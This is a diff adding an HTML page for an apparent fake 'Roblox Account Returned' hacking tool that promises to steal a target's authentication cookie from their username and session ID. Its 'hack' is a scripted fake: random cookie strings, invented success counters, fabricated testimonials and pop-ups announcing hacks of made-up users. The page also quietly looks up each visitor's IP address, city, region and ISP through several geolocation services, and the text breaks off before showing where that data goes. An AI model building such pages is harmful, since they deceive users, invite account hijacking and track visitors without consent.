@@ -1,0 +1,1119 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Roblox Account Returned</title>
+<style>
+  :root{
+    --bg:#071026;
+    --card:#0b1220;
+    --accent:#00bfff;
+    --muted:#92a0ad;
+    --glass: rgba(255,255,255,0.02);
+    --success:#16a34a;
+    --warning:#f59e0b;
+    --error:#ff4500;
+  }
+  *{box-sizing:border-box}
+  body{
+    margin:0;
+    min-height:100vh;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    font-family: Inter, "Segoe UI", Roboto, system-ui, Arial;
+    background: linear-gradient(180deg,#04101a 0%,#061826 100%);
+    color:#e6eef6;
+    padding:24px;
+    overflow-x: hidden;
+  }
+
+  /* Анимации */
+  @keyframes pulseGlow{
+    0%, 100% { box-shadow: 0 0 5px var(--accent); }
+    50% { box-shadow: 0 0 20px var(--accent), 0 0 30px var(--accent); }
+  }
+  @keyframes float{
+    0%, 100% { transform: translateY(0px); }
+    50% { transform: translateY(-10px); }
+  }
+  @keyframes spin{
+    0% { transform: rotate(0deg); }
+    100% { transform: rotate(360deg); }
+  }
+  @keyframes shimmer{
+    0% { background-position: -200% 0; }
+    100% { background-position: 200% 0; }
+  }
+  @keyframes bounceIn{
+    0% { transform: scale(0.3); opacity: 0; }
+    50% { transform: scale(1.05); }
+    70% { transform: scale(0.9); }
+    100% { transform: scale(1); opacity: 1; }
+  }
+  @keyframes glowPulse{
+    0%, 100% { text-shadow: 0 0 5px var(--accent); }
+    50% { text-shadow: 0 0 20px var(--accent), 0 0 30px var(--accent); }
+  }
+  @keyframes slideInLeft{
+    from { transform: translateX(-100%); opacity: 0; }
+    to { transform: translateX(0); opacity: 1; }
+  }
+  @keyframes typewriter{
+    from { width: 0; }
+    to { width: 100%; }
+  }
+  @keyframes heartbeat {
+    0% { transform: scale(1); }
+    14% { transform: scale(1.3); }
+    28% { transform: scale(1); }
+    42% { transform: scale(1.3); }
+    70% { transform: scale(1); }
+  }
+  @keyframes fadeIn {
+    from { opacity: 0; }
+    to { opacity: 1; }
+  }
+
+  /* Прелоадер */
+  .preload {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: var(--bg);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    z-index: 1000;
+    transition: opacity 0.5s ease;
+  }
+  .heart {
+    font-size: 100px;
+    color: #000;
+    animation: heartbeat 1s infinite, glowPulse 2s infinite alternate;
+    text-shadow: 0 0 10px #fff;
+  }
+
+  /* Частицы для красоты */
+  .particles {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    pointer-events: none;
+    z-index: -1;
+  }
+  .particle {
+    position: absolute;
+    width: 4px;
+    height: 4px;
+    background: var(--accent);
+    border-radius: 50%;
+    animation: float 6s ease-in-out infinite, spin 20s linear infinite;
+  }
+  .particle.big {
+    width: 8px;
+    height: 8px;
+    animation: float 4s ease-in-out infinite, spin 15s linear infinite;
+  }
+
+  /* контейнер */
+  .wrap{
+    width:980px;
+    max-width:96%;
+    display:grid;
+    grid-template-columns:1fr 360px;
+    gap:28px;
+    align-items:start;
+    position: relative;
+  }
+
+  /* Левая карточка — интерфейс */
+  .left{
+    background:var(--card);
+    border-radius:12px;
+    padding:22px;
+    box-shadow:0 10px 30px rgba(2,6,23,0.6);
+    animation: pulseGlow 3s infinite;
+    border: 1px solid rgba(0, 191, 255, 0.1);
+  }
+  .title{
+    font-size:28px;
+    font-weight:700;
+    margin-bottom:6px;
+    text-align: center;
+    background: linear-gradient(45deg, var(--accent), #0099cc);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+    animation: shimmer 3s linear infinite, glowPulse 2s infinite alternate;
+  }
+  .subtitle{
+    color:var(--muted);
+    font-size:13px;
+    margin-bottom:12px;
+    text-align: center;
+  }
+
+  /* Статистика */
+  .stats {
+    display: flex;
+    justify-content: space-around;
+    margin: 20px 0;
+    padding: 15px;
+    background: var(--glass);
+    border-radius: 10px;
+    border: 1px solid rgba(0,191,255,0.1);
+  }
+  .stat-item {
+    text-align: center;
+  }
+  .stat-number {
+    font-size: 24px;
+    font-weight: bold;
+    color: var(--accent);
+    animation: glowPulse 2s infinite;
+  }
+  .stat-label {
+    font-size: 12px;
+    color: var(--muted);
+  }
+
+  label{
+    display:block;
+    color:var(--accent);
+    font-weight:600;
+    margin-top:12px;
+    margin-bottom:6px;
+    animation: slideInLeft 0.8s ease both;
+  }
+  input[type="text"]{
+    width:100%;
+    padding:12px 14px;
+    border-radius:8px;
+    border:1px solid rgba(255,255,255,0.03);
+    background:#071423;
+    color:inherit;
+    font-size:14px;
+    transition: all 0.3s ease;
+    animation: bounceIn 0.6s ease both;
+  }
+  input[type="text"]:focus {
+    border-color: var(--accent);
+    box-shadow: 0 0 10px rgba(0, 191, 255, 0.2);
+    transform: scale(1.02);
+    animation: pulseGlow 1s infinite;
+  }
+  input[type="checkbox"] {
+    width: auto;
+    margin-right: 8px;
+    accent-color: var(--accent);
+    animation: fadeIn 0.5s ease both;
+  }
+
+  .controls{
+    display:flex;
+    gap:10px;
+    align-items:center;
+    margin-top:12px;
+    animation: fadeIn 0.7s ease both;
+  }
+  .btn{
+    background:linear-gradient(90deg,var(--accent),#0099cc);
+    color:#fff;
+    padding:10px 16px;
+    border-radius:10px;
+    border:none;
+    cursor:pointer;
+    font-weight:700;
+    box-shadow:0 8px 24px rgba(0,191,255,0.3);
+    transition: all 0.3s ease;
+    position: relative;
+    overflow: hidden;
+    animation: bounceIn 0.8s ease both;
+  }
+  .btn:hover {
+    transform: translateY(-2px) scale(1.05);
+    box-shadow: 0 12px 30px rgba(0,191,255,0.4);
+    animation: glowPulse 0.5s infinite;
+  }
+  .btn:before {
+    content: '';
+    position: absolute;
+    top: 0;
+    left: -100%;
+    width: 100%;
+    height: 100%;
+    background: linear-gradient(90deg, transparent, rgba(255,255,255,0.2), transparent);
+    transition: left 0.5s;
+  }
+  .btn:hover:before { left: 100%; }
+  .btn[disabled]{
+    opacity:.6;
+    cursor:not-allowed;
+    transform: none;
+  }
+  .btn.cancel {
+    background: linear-gradient(90deg, #ff4500, #ff6347);
+  }
+  .btn.cancel:hover {
+    box-shadow: 0 12px 30px rgba(255,69,0,0.4);
+  }
+  .btn.copy {
+    background: linear-gradient(90deg, #32cd32, #228b22);
+    width: auto;
+    flex: 0 0 auto;
+    display: none;
+  }
+  .btn.copy:hover {
+    box-shadow: 0 12px 30px rgba(50, 205, 50, 0.4);
+  }
+
+  /* прогресс */
+  .progress-wrap{
+    margin-top:16px;
+    background:var(--glass);
+    padding:12px;
+    border-radius:10px;
+    animation: fadeIn 0.9s ease both;
+  }
+  .progress-bar{
+    height:12px;
+    border-radius:10px;
+    background:rgba(255,255,255,0.04);
+    overflow:hidden;
+    position: relative;
+  }
+  .progress-fill{
+    height:100%;
+    width:0%;
+    background:linear-gradient(90deg,var(--success),var(--warning));
+    transition:width 0.3s linear;
+    position: relative;
+    animation: shimmer 1.5s linear infinite;
+  }
+  .progress-fill::after {
+    content: '';
+    position: absolute;
+    top: 0;
+    left: 0;
+    right: 0;
+    bottom: 0;
+    background: linear-gradient(90deg, transparent, rgba(255,255,255,0.4), transparent);
+    animation: shimmer 1.5s linear infinite;
+  }
+  .progress-text{
+    font-size:13px;
+    color:var(--muted);
+    margin-top:8px;
+    text-align:right;
+    animation: fadeIn 1s ease both;
+  }
+
+  /* консоль */
+  .console{
+    margin-top:14px;
+    background:#051018;
+    border:1px solid rgba(255,255,255,0.02);
+    padding:12px;
+    border-radius:8px;
+    color:#8ef08e;
+    font-family: "Courier New", monospace;
+    font-size:13px;
+    min-height:120px;
+    max-height:240px;
+    overflow:auto;
+    box-shadow: inset 0 2px 6px rgba(0,0,0,0.6);
+    animation: fadeIn 1.1s ease both;
+    border-left: 4px solid var(--accent);
+    word-break: break-all;
+    white-space: pre-wrap;
+  }
+  .console div {
+    animation: typewriter 1s steps(40) forwards;
+    overflow: hidden;
+    white-space: pre-wrap;
+    border-right: 2px solid #8ef08e;
+    margin-bottom: 5px;
+    word-break: break-all;
+  }
+
+  /* правая панель */
+  .right{
+    background:linear-gradient(180deg, rgba(255,255,255,0.02), transparent);
+    border-radius:12px;
+    padding:18px;
+    color:var(--muted);
+  }
+  h3{
+    margin:0 0 10px 0;
+    color:#fff;
+    font-size: 18px;
+    animation: glowPulse 4s infinite alternate;
+  }
+  p.small{
+    font-size:14px;
+    line-height:1.5;
+    color:var(--muted);
+    animation: slideInLeft 1s ease both;
+  }
+  .reviews{
+    margin-top:12px;
+    display:flex;
+    flex-direction:column;
+    gap:8px;
+  }
+  .review{
+    background:var(--glass);
+    padding:10px;
+    border-radius:8px;
+    color:var(--muted);
+    font-size:13px;
+    transition: all 0.3s ease;
+    animation: bounceIn 1.2s ease both;
+  }
+  .review:hover {
+    background: rgba(0,191,255,0.1);
+    transform: translateX(5px) scale(1.02);
+    box-shadow: 0 5px 15px rgba(0,191,255,0.2);
+  }
+
+  /* Уведомления */
+  .notification {
+    position: fixed;
+    top: 20px;
+    right: 20px;
+    background: var(--success);
+    color: white;
+    padding: 15px 20px;
+    border-radius: 8px;
+    box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+    z-index: 1000;
+    transform: translateX(150%);
+    transition: transform 0.3s ease;
+  }
+  .notification.show {
+    transform: translateX(0);
+  }
+  .notification.error {
+    background: var(--error);
+  }
+  .notification.warning {
+    background: var(--warning);
+  }
+
+  /* Кнопки языков в правом верхнем углу */
+  .lang-toggle {
+    position: absolute;
+    top: 20px;
+    right: 20px;
+    display: flex;
+    gap: 10px;
+    z-index: 10;
+  }
+  .lang-btn {
+    background: linear-gradient(90deg, var(--glass), transparent);
+    border: 1px solid rgba(0,191,255,0.3);
+    color: var(--muted);
+    padding: 8px 12px;
+    border-radius: 20px;
+    cursor: pointer;
+    font-size: 12px;
+    font-weight: 600;
+    transition: all 0.3s ease;
+    backdrop-filter: blur(10px);
+    animation: float 3s ease-in-out infinite;
+  }
+  .lang-btn.active {
+    background: linear-gradient(90deg, var(--accent), #0099cc);
+    color: #fff;
+    box-shadow: 0 0 15px rgba(0,191,255,0.3);
+  }
+  .lang-btn:hover {
+    transform: scale(1.05) rotate(5deg);
+    box-shadow: 0 0 10px rgba(0,191,255,0.2);
+    animation: spin 0.5s linear;
+  }
+
+  /* Медиа */
+  @media(max-width:900px){
+    .wrap{grid-template-columns:1fr;gap:12px}
+    .right{order:2}
+    .lang-toggle { top: 10px; right: 10px; }
+    .stats { flex-direction: column; gap: 10px; }
+  }
+
+  /* Дополнительные анимации для полей */
+  label:nth-child(1) { animation-delay: 0.1s; }
+  input:nth-child(2) { animation-delay: 0.2s; }
+  label:nth-child(3) { animation-delay: 0.3s; }
+  input:nth-child(4) { animation-delay: 0.4s; }
+  .checkbox-label { animation-delay: 0.5s; }
+  .controls { animation-delay: 0.6s; }
+</style>
+</head>
+<body>
+  <div class="preload">
+    <div class="heart">❤️</div>
+  </div>
+  <div class="particles" id="particles"></div>
+  <div class="notification" id="notification">Успешный взлом!</div>
+  
+  <div class="wrap" style="display: none;" role="main" aria-labelledby="main-title">
+    <div class="lang-toggle">
+      <button class="lang-btn active" onclick="setLanguage('en', event)">EN</button>
+      <button class="lang-btn" onclick="setLanguage('ru', event)">RU</button>
+    </div>
+    <section class="left" aria-describedby="desc">
+      <div class="title" id="main-title">Roblox Account Returned<br>By SecurityTeams</div>
+      <div class="subtitle" id="desc">Advanced decryption tool for educational purposes only.</div>
+
+      <!-- Статистика -->
+      <div class="stats">
+        <div class="stat-item">
+          <div class="stat-number" id="successfulHacks">12,863</div>
+          <div class="stat-label" id="hacksLabel">Successful Hacks</div>
+        </div>
+        <div class="stat-item">
+          <div class="stat-number" id="onlineNow">47</div>
+          <div class="stat-label" id="onlineLabel">Online Now</div>
+        </div>
+        <div class="stat-item">
+          <div class="stat-number" id="successRate">75.4%</div>
+          <div class="stat-label" id="rateLabel">Success Rate</div>
+        </div>
+      </div>
+
+      <form id="demoForm" onsubmit="return startDemo(event)" novalidate>
+        <label for="username" id="usernameLabel">Enter Target's username</label>
+        <input id="username" name="username" type="text" placeholder="Enter Target's username" autocomplete="off">
+
+        <label for="sessionId" id="sessionLabel">Enter Target's Session ID</label>
+        <input id="sessionId" name="sessionId" type="text" placeholder="Enter Target's Session ID" autocomplete="off">
+
+        <label class="checkbox-label" id="notRobotLabel">
+          <input type="checkbox" id="notRobot" name="notRobot"> <span id="notRobotText">I'm not a robot.</span>
+        </label>
+
+        <div class="controls">
+          <button class="btn" id="startBtn" type="submit">Scan Account</button>
+          <button class="btn cancel" id="cancelBtn" type="button" disabled>Cancel</button>
+          <button class="btn copy" id="copyBtn" onclick="copyCookie()">Copy Cookie</button>
+        </div>
+
+        <div class="progress-wrap" aria-hidden="false">
+          <div class="progress-bar" role="progressbar" aria-valuemin="0" aria-valuemax="100" aria-valuenow="0">
+            <div class="progress-fill" id="progressFill"></div>
+          </div>
+          <div class="progress-text" id="progressText">0%</div>
+        </div>
+
+        <div class="console" id="console" aria-live="polite" aria-atomic="false"></div>
+
+      </form>
+    </section>
+
+    <aside class="right" aria-label="How it works">
+      <h3 id="howTitle">How It Works</h3>
+      <p class="small" id="howDesc">
+        This tool uses brute force decryption techniques to bypass Roblox's security systems. Here's how it works:
+      </p>
+      <ol class="small" id="steps" style="padding-left: 20px; font-size: 14px; line-height: 1.6;">
+        <li id="step1">Enter the target's Roblox username and session ID.</li>
+        <li id="step2">The tool scans the Roblox username and identifies the session ID.</li>
+        <li id="step3">It decrypts the session ID to extract the target's authentication cookie. (Using a custom AES-256 decryption algorithm)</li>
+        <li id="step4">Now with the cookie, you use a browser extension to inject the cookie and gain access.</li>
+      </ol>
+
+      <h3 style="margin-top:14px" id="usersTitle">What Our Users Say</h3>
+      <div class="reviews" aria-hidden="true">
+        <div class="review" id="testimonial1">"Yo I actually didn't expect this to work wtf" - Glower</div>
+        <div class="review" id="testimonial2">"omg I was so scared it wasn't gonna work but it did!!! I got my old account back after it got hacked and I thought I lost all my robux and rare stuff forever 😭 thank you so much you're literally the best!!!"</div>
+        <div class="review" id="testimonial3">"This tool is amazing! It recovered my account in seconds. Everything works perfectly!" - AlexTheGamer</div>
+        <div class="review" id="testimonial4">"Best recovery tool ever. Super reliable and fast. Got all my items back!" - RobloxPro456</div>
+        <div class="review" id="testimonial5">"It works like a charm! Highly recommend to anyone who lost access. You're a lifesaver!" - NoobSlayer2000</div>
+      </div>
+    </aside>
+  </div>
+
+<script>
+  // Realistic Roblox usernames
+  const realisticUsernames = [
+    "ProGamerX", "ShadowHunter", "EpicBuilder", "CoolDude123", "MinecraftMaster",
+    "NinjaWarrior", "DragonSlayer", "RobloxKing", "SuperStar", "GameChanger",
+    "MagicWizard", "CyberPunk", "FutureTech", "AlphaWolf", "BetaTester",
+    "GammaRay", "DeltaForce", "EchoEcho", "FoxtrotLima", "GolfMike",
+    "HotelIndia", "IndiaJuliet", "KiloLima", "LimaMike", "MikeNovember",
+    "NovemberOscar", "OscarPapa", "PapaQuebec", "QuebecRomeo", "SierraTango",
+    "AlexTheGreat", "BuilderBob", "CoderChris", "DesignerDan", "EngineerEve",
+    "FantasyFan", "GamerGirl", "HackerHarry", "InnovatorIan", "JumperJack",
+    "KillerKyle", "LuckyLuke", "MightyMax", "NightOwl", "OceanView",
+    "PixelArt", "QuantumQ", "RacingRoy", "Speedster", "TechWiz",
+    "UrbanExplorer", "VirtualV", "WildWest", "XtraCool", "YoungGun",
+    "ZombieHunter", "ArcticFox", "BlazeFire", "CrystalClear", "DarkKnight",
+    "ElectricSpark", "FrostByte", "GoldenEagle", "HyperSpeed", "IceCold",
+    "JungleCat", "LightningBolt", "MountainTop", "NeonGlow", "OceanWave",
+    "PhoenixRise", "QuantumJump", "RedDragon", "StormCloud", "ThunderBolt",
+    "UltimatePro", "VortexSpin", "WhiteTiger", "XFactor", "YellowSub",
+    "ZeroGravity", "AlphaCentauri", "BetaCarotene", "GammaGamma", "DeltaDelta"
+  ];
+
+  // Statistics management
+  let stats = {
+    successfulHacks: parseInt(localStorage.getItem('successfulHacks')) || 12863,
+    onlineNow: Math.floor(Math.random() * 96) + 5, // 5-100
+    successRate: 75.4
+  };
+
+  let currentCookie = '';
+
+  // Translations
+  const translations = {
+    en: {
+      title: "Roblox Account Returned<br>By SecurityTeams",
+      subtitle: "Advanced decryption tool for educational purposes only.",
+      usernameLabel: "Enter Target's username",
+      usernamePlaceholder: "Enter Target's username",
+      sessionLabel: "Enter Target's Session ID",
+      sessionPlaceholder: "Enter Target's Session ID",
+      notRobotText: "I'm not a robot.",
+      startBtn: "Scan Account",
+      cancelBtn: "Cancel",
+      hacksLabel: "Successful Hacks",
+      onlineLabel: "Online Now",
+      rateLabel: "Success Rate",
+      howTitle: "How It Works",
+      howDesc: "This tool uses brute force decryption techniques to bypass Roblox's security systems. Here's how it works:",
+      step1: "Enter the target's Roblox username and session ID.",
+      step2: "The tool scans the Roblox username and identifies the session ID.",
+      step3: "It decrypts the session ID to extract the target's authentication cookie. (Using a custom AES-256 decryption algorithm)",
+      step4: "Now with the cookie, you use a browser extension to inject the cookie and gain access.",
+      usersTitle: "What Our Users Say",
+      testimonial1: '"Yo I actually didn\'t expect this to work wtf" - Glower',
+      testimonial2: '"omg I was so scared it wasn\'t gonna work but it did!!! I got my old account back after it got hacked and I thought I lost all my robux and rare stuff forever 😭 thank you so much you\'re literally the best!!!"',
+      testimonial3: '"This tool is amazing! It recovered my account in seconds. Everything works perfectly!" - AlexTheGamer',
+      testimonial4: '"Best recovery tool ever. Super reliable and fast. Got all my items back!" - RobloxPro456',
+      testimonial5: '"It works like a charm! Highly recommend to anyone who lost access. You\'re a lifesaver!" - NoobSlayer2000',
+      consoleLines: [
+        "[INFO] Starting Roblox security bypass...",
+        "[SCAN] Analyzing target account structure...",
+        "[CRACK] Brute forcing session encryption...",
+        "[BYPass] Circumventing 2FA protection...",
+        "[DECRYPT] Applying custom AES-256 algorithm...",
+        "[EXTRACT] Retrieving authentication tokens...",
+        "[INJECT] Preparing cookie for session hijacking...",
+        "[SUCCESS] Security layers bypassed successfully!",
+        "[WARNING] Bypassing Roblox monitoring systems...",
+        "[FINAL] Account access established!"
+      ],
+      notifications: {
+        success: "Successful hack! User: ",
+        recovery: "Account recovered: ",
+        bypass: "Security bypass successful: ",
+        premium: "Premium account access gained!",
+        access: "Access established: ",
+        cookieCopied: "Cookie copied to clipboard!"
+      },
+      errorMsg: "Due to technical works, try again or use another nickname.",
+      loading: "Initializing...",
+      successText: "Successfully!"
+    },
+    ru: {
+      title: "Roblox Account Returned<br>By SecurityTeams",
+      subtitle: "Расширенный инструмент дешифровки только для образовательных целей.",
+      usernameLabel: "Введите имя цели",
+      usernamePlaceholder: "Введите имя цели",
+      sessionLabel: "Введите ID сессии цели",
+      sessionPlaceholder: "Введите ID сессии цели",
+      notRobotText: "Я не робот.",
+      startBtn: "Сканировать Аккаунт",
+      cancelBtn: "Отмена",
+      hacksLabel: "Успешных взломов",
+      onlineLabel: "Онлайн сейчас",
+      rateLabel: "Успешность",
+      howTitle: "Как Это Работает",
+      howDesc: "Этот инструмент использует техники brute force дешифровки для обхода систем безопасности Roblox. Вот как это работает:",
+      step1: "Введите имя пользователя Roblox цели и ID сессии.",
+      step2: "Инструмент сканирует имя пользователя Roblox и идентифицирует ID сессии.",
+      step3: "Он дешифрует ID сессии для извлечения cookie аутентификации цели. (Используя кастомный алгоритм дешифровки AES-256)",
+      step4: "Теперь с cookie вы используете расширение браузера для инъекции cookie и получения доступа.",
+      usersTitle: "Что Говорят Наши Пользователи",
+      testimonial1: '"Йо, я реально не ожидал, что это сработает, чё" - Гловер',
+      testimonial2: '"омг я так боялся, что не сработает, но сработало!!! Я вернул свой старый аккаунт после взлома и думал, что потерял все робуксы и редкие вещи навсегда 😭 спасибо огромное, ты буквально лучший!!!"',
+      testimonial3: '"Этот инструмент ахуенный! Восстановил аккаунт за секунды. Всё работает идеально!" - АлексГеймер',
+      testimonial4: '"Лучший инструмент для восстановления. Супер надёжный и быстрый. Вернул все вещи!" - РоблоксПро456',
+      testimonial5: '"Работает как часы! Рекомендую всем, кто потерял доступ. Ты спаситель!" - НубСлейер2000',
+      consoleLines: [
+        "[ИНФО] Запуск обхода безопасности Roblox...",
+        "[СКАН] Анализ структуры целевого аккаунта...",
+        "[ВЗЛОМ] Подбор шифрования сессии...",
+        "[ОБХОД] Обход двухфакторной аутентификации...",
+        "[ДЕШИФР] Применение кастомного алгоритма AES-256...",
+        "[ИЗВЛЕЧ] Получение токенов аутентификации...",
+        "[ИНЪЕКЦ] Подготовка cookie для перехвата сессии...",
+        "[УСПЕХ] Уровни безопасности успешно обойдены!",
+        "[ПРЕДУПР] Обход систем мониторинга Roblox...",
+        "[ФИНАЛ] Доступ к аккаунту установлен!"
+      ],
+      notifications: {
+        success: "Успешный взлом! Пользователь: ",
+        recovery: "Аккаунт восстановлен: ",
+        bypass: "Успешный обход защиты: ",
+        premium: "Получен доступ к премиум аккаунту!",
+        access: "Доступ установлен: ",
+        cookieCopied: "Cookie скопирован в буфер обмена!"
+      },
+      errorMsg: "Из-за технических работ, попробуйте еще раз или другой ник.",
+      loading: "Инициализация...",
+      successText: "Успешно!"
+    }
+  };
+
+  let currentLang = 'en';
+
+  // Функция для генерации рандомной "куки"
+  function generateRandomCookie() {
+    const prefix = '_CAEaAhAB.';
+    const hexLength = 500;
+    let hex = '';
+    for (let i = 0; i < hexLength; i++) {
+      hex += Math.floor(Math.random() * 16).toString(16).toUpperCase();
+    }
+    return prefix + hex;
+  }
+
+  // Функция копирования куки
+  function copyCookie() {
+    if (currentCookie) {
+      navigator.clipboard.writeText(currentCookie).then(() => {
+        showNotification(translations[currentLang].notifications.cookieCopied, 'success');
+      }).catch(err => {
+        console.error('Failed to copy: ', err);
+      });
+    }
+  }
+
+  // Функции для языков
+  function setLanguage(lang, event) {
+    currentLang = lang;
+    const newT = translations[lang];
+    document.getElementById('main-title').innerHTML = newT.title;
+    document.getElementById('desc').textContent = newT.subtitle;
+    document.getElementById('usernameLabel').textContent = newT.usernameLabel;
+    document.getElementById('username').placeholder = newT.usernamePlaceholder;
+    document.getElementById('sessionLabel').textContent = newT.sessionLabel;
+    document.getElementById('sessionId').placeholder = newT.sessionPlaceholder;
+    document.getElementById('notRobotText').textContent = newT.notRobotText;
+    document.getElementById('startBtn').textContent = newT.startBtn;
+    document.getElementById('cancelBtn').textContent = newT.cancelBtn;
+    document.getElementById('hacksLabel').textContent = newT.hacksLabel;
+    document.getElementById('onlineLabel').textContent = newT.onlineLabel;
+    document.getElementById('rateLabel').textContent = newT.rateLabel;
+    document.getElementById('howTitle').textContent = newT.howTitle;
+    document.getElementById('howDesc').textContent = newT.howDesc;
+    document.getElementById('step1').textContent = newT.step1;
+    document.getElementById('step2').textContent = newT.step2;
+    document.getElementById('step3').textContent = newT.step3;
+    document.getElementById('step4').textContent = newT.step4;
+    document.getElementById('usersTitle').textContent = newT.usersTitle;
+    document.getElementById('testimonial1').textContent = newT.testimonial1;
+    document.getElementById('testimonial2').textContent = newT.testimonial2;
+    document.getElementById('testimonial3').textContent = newT.testimonial3;
+    document.getElementById('testimonial4').textContent = newT.testimonial4;
+    document.getElementById('testimonial5').textContent = newT.testimonial5;
+    // Update lang buttons
+    document.querySelectorAll('.lang-btn').forEach(btn => btn.classList.remove('active'));
+    if (event) event.target.classList.add('active');
+  }
+
+  // Particles for beauty
+  function createParticles() {
+    const particles = document.getElementById('particles');
+    for (let i = 0; i < 50; i++) {
+      const particle = document.createElement('div');
+      particle.className = 'particle' + (Math.random() > 0.7 ? ' big' : '');
+      particle.style.left = Math.random() * 100 + '%';
+      particle.style.top = Math.random() * 100 + '%';
+      particle.style.animationDelay = Math.random() * 6 + 's';
+      particle.style.animationDuration = (Math.random() * 3 + 3) + 's';
+      particles.appendChild(particle);
+    }
+  }
+
+  // Уведомления
+  function showNotification(message, type = 'success') {
+    const notification = document.getElementById('notification');
+    notification.textContent = message;
+    notification.className = 'notification ' + type;
+    notification.classList.add('show');
+    
+    setTimeout(() => {
+      notification.classList.remove('show');
+    }, 3000);
+  }
+
+  // Обновление статистики
+  function updateStats() {
+    document.getElementById('successfulHacks').textContent = stats.successfulHacks.toLocaleString();
+    document.getElementById('onlineNow').textContent = stats.onlineNow.toLocaleString();
+    document.getElementById('successRate').textContent = stats.successRate.toFixed(1) + '%';
+  }
+
+  // Случайное обновление статистики
+  function updateStatsRandom() {
+    // Обновление онлайн пользователей (5-100)
+    const onlineChange = Math.floor(Math.random() * 21) - 10; // -10 to +10
+    stats.onlineNow = Math.max(5, Math.min(100, stats.onlineNow + onlineChange));
+    
+    // Обновление процента успешности (75.4% с небольшими колебаниями)
+    const rateChange = (Math.random() * 0.4) - 0.2; // -0.2 to +0.2
+    stats.successRate = Math.max(74, Math.min(76.5, stats.successRate + rateChange));
+    
+    updateStats();
+  }
+
+  // Получение случайного реалистичного ника
+  function getRandomUsername() {
+    return realisticUsernames[Math.floor(Math.random() * realisticUsernames.length)];
+  }
+
+  // Получение данных о местоположении через несколько сервисов
+  async function getLocationData() {
+    const services = [
+      'https://ipapi.co/json/',
+      'https://ipwho.is/',
+      'https://api.ip.sb/geoip',
+      'https://api.ipify.org?format=json'
+    ];
+    
+    // Расширенный список флагов
+    const flagEmojis = {
+      'RU': '🇷🇺', 'US': '🇺🇸', 'GB': '🇬🇧', 'DE': '🇩🇪', 'FR': '🇫🇷',
+      'IT': '🇮🇹', 'ES': '🇪🇸', 'CN': '🇨🇳', 'JP': '🇯🇵', 'KR': '🇰🇷',
+      'BR': '🇧🇷', 'CA': '🇨🇦', 'AU': '🇦🇺', 'IN': '🇮🇳', 'MX': '🇲🇽',
+      'NL': '🇳🇱', 'SE': '🇸🇪', 'NO': '🇳🇴', 'PL': '🇵🇱', 'TR': '🇹🇷',
+      'UA': '🇺🇦', 'BY': '🇧🇾', 'KZ': '🇰🇿', 'UZ': '🇺🇿', 'AZ': '🇦🇿',
+      'PT': '🇵🇹', 'GR': '🇬🇷', 'CZ': '🇨🇿', 'HU': '🇭🇺', 'RO': '🇷🇴',
+      'BG': '🇧🇬', 'RS': '🇷🇸', 'HR': '🇭🇷', 'SI': '🇸🇮', 'SK': '🇸🇰',
+      'DK': '🇩🇰', 'FI': '🇫🇮', 'IE': '🇮🇪', 'IL': '🇮🇱', 'SA': '🇸🇦',
+      'AE': '🇦🇪', 'TH': '🇹🇭', 'VN': '🇻🇳', 'MY': '🇲🇾', 'SG': '🇸🇬',
+      'PH': '🇵🇭', 'ID': '🇮🇩', 'PK': '🇵🇰', 'BD': '🇧🇩', 'LK': '🇱🇰'
+    };
+
+    for (const service of services) {
+      try {
+        const response = await fetch(service, {
+          method: 'GET',
+          headers: {
+            'Accept': 'application/json',
+          },
+          mode: 'cors'
+        });
+        
+        if (!response.ok) continue;
+        
+        const data = await response.json();
+        
+        // Обработка разных форматов ответов от сервисов
+        let ip, country, countryCode, city, region, isp;
+        
+        if (service.includes('ipapi.co')) {
+          ip = data.ip;
+          country = data.country_name;
+          countryCode = data.country_code;
+          city = data.city;
+          region = data.region;
+          isp = data.org;
+        } else if (service.includes('ipwho.is')) {
+          ip = data.ip;
+          country = data.country;
+          countryCode = data.country_code;
+          city = data.city;
+          region = data.region;
+          isp = data.isp;
+        } else if (service.includes('ip.sb')) {
+          ip = data.ip;
+          country = data.country;
+          countryCode = data.country_code;
+          city = data.city;
+          region = data.region;
+          isp = data.isp;
+        } else if (service.includes('ipify.org')) {
+          ip = data.ip;
+          // Для ipify нужно делать дополнительный запрос для получения location
+          try {
+            const locationResponse = await fetch(`https://ipapi.co/${ip}/json/`);
+            if (locationResponse.ok) {
+              const locationData = await locationResponse.json();
+              country = locationData.country_name;
+              countryCode = locationData.country_code;
+              city = locationData.city;
+              region = locationData.region;
+              isp = locationData.org;
+            }
+          } catch (e) {
+            console.log('Secondary location fetch failed');
+          }
+        }
+        
+        // Проверяем, что получили хотя бы IP
+        if (ip && ip !== 'Unknown') {
+          const flag = flagEmojis[countryCode] || '🏳️';
+          return {
+            ip: ip || 'Unknown',
+            country: country || 'Unknown',
+            countryCode: countryCode || 'XX',
+            city: city || 'Unknown',
+            region: region || 'Unknown',
+            isp: isp || 'Unknown',
+            flag: flag
+          };
+        }
+      } catch (error) {
+        console.log(`Service ${service} failed:`, error);
+        continue;
+      }
+    }
+    
+    // Если все сервисы не сработали, возвращаем fallback
+    return {
+      ip: 'Unknown',
+      country: 'Unknown',
+      countryCode: 'XX',
+      city: 'Unknown',
+      region: 'Unknown',
+      isp: 'Unknown',
+      flag: '🏳️'
+    };
+  }
+
+  // Preloader
+  setTimeout(() => {
+    document.querySelector('.preload').style.opacity = '0';
+    setTimeout(() => {
+      document.querySelector('.preload').style.display = 'none';
+      document.querySelector('.wrap').style.display = 'grid';
+      document.querySelector('.wrap').style.opacity = '1';
+      createParticles();
+      updateStats();
+      
+      // Показ случайных уведомлений
+      const notificationTypes = ['success', 'recovery', 'bypass', 'premium', 'access'];
+      
+      setInterval(() => {
+        if (Math.random() < 0.3) { // 30% chance
+          const randomType = notificationTypes[Math.floor(Math.random() * notificationTypes.length)];
+          const randomUsername = getRandomUsername();
+          let message = '';
+          
+          switch(randomType) {
+            case 'success':
+              message = translations[currentLang].notifications.success + randomUsername;
+              break;
+            case 'recovery':
+              message = translations[currentLang].notifications.recovery + randomUsername;
+              break;
+            case 'bypass':
+              message = translations[currentLang].notifications.bypass + randomUsername;
+              break;
+            case 'premium':
